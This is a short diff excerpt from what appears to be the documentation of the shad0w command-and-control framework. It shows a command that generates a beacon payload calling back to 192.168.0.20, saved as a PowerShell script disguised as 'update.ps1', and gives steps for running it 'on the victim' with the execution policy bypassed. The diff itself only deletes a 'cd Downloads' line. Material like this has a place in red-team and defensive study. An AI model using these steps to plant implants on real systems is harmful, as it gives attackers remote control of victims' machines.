@@ -219,7 +219,6 @@ shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f psh -o update.ps1
 To execute locally on the victim: 
 
 ```
-C:\Users\lee>cd Downloads
 C:\Users\lee\Downloads>powershell -nop -exec bypass
 PS C:\Users\lee\Downloads>.\update.ps1
 ```
